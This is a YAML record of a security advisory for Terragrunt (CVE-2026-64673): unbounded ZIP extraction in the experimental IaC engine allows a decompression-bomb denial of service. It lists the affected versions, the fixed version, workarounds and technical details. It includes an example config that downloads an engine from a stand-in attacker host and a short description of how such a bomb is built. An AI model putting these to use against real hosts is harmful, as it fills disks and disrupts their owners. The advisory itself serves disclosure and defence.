@@ -1,0 +1,95 @@
+advisory_id: GHSA-qchr-fph4-5x9f
+datasource_id: github_osv/GHSA-qchr-fph4-5x9f
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-qchr-fph4-5x9f/GHSA-qchr-fph4-5x9f.json
+aliases:
+  - CVE-2026-64673
+summary: |
+  Terragrunt: Engine ZIP archive extraction has no size or file-count limits, enabling decompression bomb DoS
+  ### Summary
+
+  Terragrunt's experimental IaC engine feature downloads an engine archive from the location given by the `engine.source` value in your Terragrunt configuration and extracts it locally. When that source is a direct URL, Terragrunt unpacks the returned ZIP archive without limiting the size of the extracted files or how many files are written to disk. A maliciously crafted, highly compressed archive (a "[ZIP bomb](https://en.wikipedia.org/wiki/Zip_bomb)", meaning a small compressed file that expands to a very large payload) can therefore fill all available disk space on the machine running Terragrunt, causing a denial of service.
+
+  ### Impact
+
+  Anyone who runs Terragrunt against a configuration that points the experimental IaC engine at an attacker-controlled URL can have the host's disk filled.
+
+  Two conditions must both hold for the flaw to be reachable, which limits exposure in practice:
+
+  1. The experimental IaC engine is enabled with `--experiment iac-engine`. It is off by default, so anyone who has not opted in is unaffected.
+  2. The `engine.source` value is a direct URL you do not control, and you run Terragrunt against that configuration.
+
+  ### Affected Versions
+
+  - Terragrunt `< v1.1.1`, and only when the experimental IaC engine is enabled.
+
+  ### Patches
+
+  This vulnerability has been resolved in Terragrunt version `v1.1.1`.
+
+  All users are strongly advised to upgrade.
+
+  ### Workarounds
+
+  If you cannot upgrade immediately, any of the following reduces or removes exposure:
+
+  - Keep the experimental IaC engine disabled. The feature is opt-in, so if you do not pass `--experiment iac-engine` or use `--experiment-mode`, this code path is never reached.
+  - Point `engine.source` only at locations you control and trust, such as Gruntwork hosted engines or an internal registry you can vouch for, rather than an arbitrary third-party URL. Treat the engine source as you would any executable you run.
+
+  ### Technical Details
+
+  When the experimental IaC engine is enabled, Terragrunt reads the `engine` block from your configuration:
+
+  ```hcl
+  engine {
+    source  = "https://attacker.example.com/engine.zip"
+    version = "0.0.1"
+  }
+  ```
+
+  If `source` contains a URL scheme (`://`), Terragrunt treats it as a direct download: it fetches the ZIP and unpacks it into a temporary directory. On this path the decompressor is created with no per-file size limit and no cap on the number of files; both default to unlimited. Because nothing bounds the volume of extracted data, a small archive with an extreme compression ratio expands into an unbounded amount of data on disk. An attacker can, for example, pack many entries that each decompress to a large block of zero bytes, at a ratio near 1000:1, so that a download of about one megabyte writes a gigabyte or more.
+
+  ## Credit
+
+  Terragrunt would like to thank alanturing881 ([@alanturing881](https://github.com/alanturing881)) for discovering and responsibly disclosing this vulnerability.
+impacted_packages: []
+severities:
+  - score: '6.0'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-qchr-fph4-5x9f/GHSA-qchr-fph4-5x9f.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-409
+references:
+  - url: https://github.com/gruntwork-io/terragrunt
+    reference_type:
+    reference_id:
+  - url: https://github.com/gruntwork-io/terragrunt/commit/6bc00883791026ed729c5682f88c584ffa0d6ff0
+    reference_type:
+    reference_id:
+  - url: https://github.com/gruntwork-io/terragrunt/pull/6437
+    reference_type:
+    reference_id:
+  - url: https://github.com/gruntwork-io/terragrunt/security/advisories/GHSA-qchr-fph4-5x9f
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-64673
+    reference_type:
+    reference_id: CVE-2026-64673
+  - url: https://github.com/gruntwork-io/terragrunt/releases/tag/v1.1.1
+    reference_type: other
+    reference_id: v1.1.1
+exploits: []
+status: Published
+date_published: '2026-12-08 21:17:40+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '5.4'
+  risk_score: '2.7'
